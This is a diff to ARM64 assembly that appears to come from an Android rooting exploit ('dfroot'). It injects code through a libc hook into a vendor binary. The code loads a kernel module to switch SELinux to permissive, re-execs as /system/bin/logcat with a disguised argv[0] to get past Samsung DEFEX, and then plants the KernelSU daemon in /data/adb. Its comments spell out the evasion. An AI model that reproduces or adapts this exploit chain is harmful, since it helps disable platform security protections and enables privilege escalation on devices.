@@ -10,7 +10,9 @@
 
 libc_data:
 executable_path:
-    .asciz "/vendor/bin/dumpsys"
+    .asciz "/vendor/bin/modprobe"
+stage2_argv0:
+    .asciz "dfroot-stage2"
 lib_path:
     .asciz "/vendor/lib64/libbinderdebug.so"
 mod_args:
@@ -25,8 +27,6 @@ root_path:
     .asciz "/"
 mutex_path:
     .asciz "/dev/df"
-task_name:
-    .asciz "logcat"
 mark_modprobe:
     .asciz "/dev/dfm0"
 mark_mod_fail:
@@ -57,6 +57,8 @@ mark_read_ret:
     .asciz "/dev/dfmR"
 mark_open_ret:
     .asciz "/dev/dfmO"
+mark_phaseb_fail:
+    .asciz "/dev/dfmD"
     .global libc_ksud_proc_path_off
 libc_ksud_proc_path_off:
     .int s2_ksud_proc_path - libc_data
@@ -160,7 +162,7 @@ libc_start:
 
     // x0 -> int argc
     ldr     w1, [x0]            // w1 = argc
-    cbz     w1, matched      // argc == 0, run directly
+    cbz     w1, phase_a      // argc == 0, run phase A directly
 
     // argv layout: int argc; int pad; char *argv[argc];
     add     x2, x0, #8
@@ -173,21 +175,25 @@ strcmp_loop:
     ldrb    w5, [x3], #1
     ldrb    w6, [x4], #1
     cmp     w5, w6
-    b.ne    return_now
+    b.ne    check_phase_b
     cbnz    w5, strcmp_loop     // not at '\0' yet, keep comparing
+    b       phase_a
 
-matched:
-    // argv[0] == executable_path
+check_phase_b:
+    ldr     x3, [x2]
+    adr     x4, stage2_argv0
+strcmp_b_loop:
+    ldrb    w5, [x3], #1
+    ldrb    w6, [x4], #1
+    cmp     w5, w6
+    b.ne    return_now
+    cbnz    w5, strcmp_b_loop
+    b       phase_b
 
-    // Rename the task so Samsung DEFEX does not treat this process as
-    // modprobe/toolbox when it opens /data/adb/ksud.
-    mov     x0, #15          // PR_SET_NAME
-    adr     x1, task_name
-    mov     x2, xzr
-    mov     x3, xzr
-    mov     x4, xzr
-    mov     x8, #167         // SYS_prctl
-    svc     0
+phase_a:
+    // argv[0] == /vendor/bin/modprobe (stage 1's child). Load the KO to put
+    // SELinux in permissive mode. DEFEX still treats this executable as
+    // toolbox, so do not touch /data from here.
 
     // open lib
     mov     x0, -100
@@ -221,7 +227,22 @@ mod_loaded:
     svc     0
 
     create_mark mark_modprobe
-    b mod_ok
+
+    // Re-exec /system/bin/logcat with a unique argv[0]. SELinux is now
+    // permissive, and the process exe path becomes /system/bin/logcat, which
+    // DEFEX allows to access /data. Phase B resumes in the libc hook below.
+    sub     sp, sp, 32
+    adr     x0, stage2_argv0
+    str     x0, [sp]
+    str     xzr, [sp, 8]
+    adr     x0, logcat_path
+    mov     x1, sp
+    mov     x2, xzr
+    mov     x8, #SYS_execve
+    svc     0
+    add     sp, sp, 32
+    create_mark mark_phaseb_fail
+    b       drop_mutex
 
 mod_load_fail:
     // The module refused to load (vermagic/KMI). Loading ksud anyway would
@@ -229,13 +250,13 @@ mod_load_fail:
     create_mark mark_mod_fail
     b    drop_mutex
 
-mod_ok:
-
-    // Copy ksud from memfd to /dev/.ksud (bind mount target) and
-    // /data/system/ksud (--stage-from). 4096-byte buffer, and every write is
-    // looped to completion: a short write used to leave a truncated ksud.
-    // 4112 = 16 bytes of bookkeeping + the 4096-byte buffer; ADD/SUB
-    // immediates stop at 4095, so the frame is sized through x9.
+phase_b:
+    // argv[0] == dfroot-stage2: running as /system/bin/logcat after the module
+    // load. Copy ksud from memfd to /data/adb/ksud (bind mount source and
+    // --stage-from). 4096-byte buffer, and every write is looped to
+    // completion: a short write used to leave a truncated ksud. 4112 = 16
+    // bytes of bookkeeping + the 4096-byte buffer; ADD/SUB immediates stop at
+    // 4095, so the frame is sized through x9.
     mov  x9, #4112
     sub  sp, sp, x9
 
